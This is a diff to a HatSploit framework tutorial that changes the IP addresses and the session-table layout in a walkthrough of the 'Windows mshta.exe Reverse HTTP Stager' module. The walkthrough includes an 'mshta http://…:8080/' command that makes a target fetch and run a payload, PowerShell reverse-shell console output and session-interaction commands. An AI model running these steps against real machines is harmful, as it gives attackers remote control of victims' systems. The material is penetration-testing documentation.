@@ -34,7 +34,7 @@ Payload Options (windows/generic/powershell_reverse_tcp):
 
 Lucky, as you can see, we use `windows/generic/powershell_reverse_tcp` pre-configured by the module payload. This payload will be sent by the module to establish a PowerShell reverse tcp shell with our HatSploit, and we'll get the session opened.
 
-Now we should just execute the `run` command to start our http server and wait for connections. For our module config, `mshta` command will look like this - `mshta http://192.168.2.110:8080/`
+Now we should just execute the `run` command to start our http server and wait for connections. For our module config, `mshta` command will look like this - `mshta http://192.168.1.95:8080/`
 
 After this command executed, we will get the session.
 
@@ -43,10 +43,10 @@ After this command executed, we will get the session.
 [*] Starting HTTP server on port 8080...
 [*] Listening on port 8888...
 [*] Listening for connections...
-[*] Connecting to 192.168.56.101...
+[*] Connecting to 192.168.1.65...
 [*] Sending payload stage...
 [*] Executing payload...
-[*] Connecting to 192.168.56.101...
+[*] Connecting to 192.168.1.65...
 [*] Establishing connection...
 [+] Session 0 opened!
 (hsf: exploit: Windows mshta.exe Reverse HTTP Stager)>
@@ -57,13 +57,13 @@ Let's check that this works correctly. I'll spawn an interactive connection with
 ```
 (hsf: exploit: Windows mshta.exe Reverse HTTP Stager)> sessions -l
  
-Opened Sessions (windows):
+Opened Sessions:
  
-    ID    Type     Host             Port    
-    --    ----     ----             ----    
-    0     shell    192.168.2.114    8888    
+    ID    Platform    Type     Host            Port    
+    --    --------    ----     ----            ----    
+    0     windows     shell    192.168.1.65    8888    
  
-(hsf: exploit: Windows mshta.exe Reverse HTTP Stager)> sessions -i windows 0
+(hsf: exploit: Windows mshta.exe Reverse HTTP Stager)> sessions -i 0
 [*] Interacting with session 0...
 [+] Interactive connection spawned!
 [i] Type commands below.
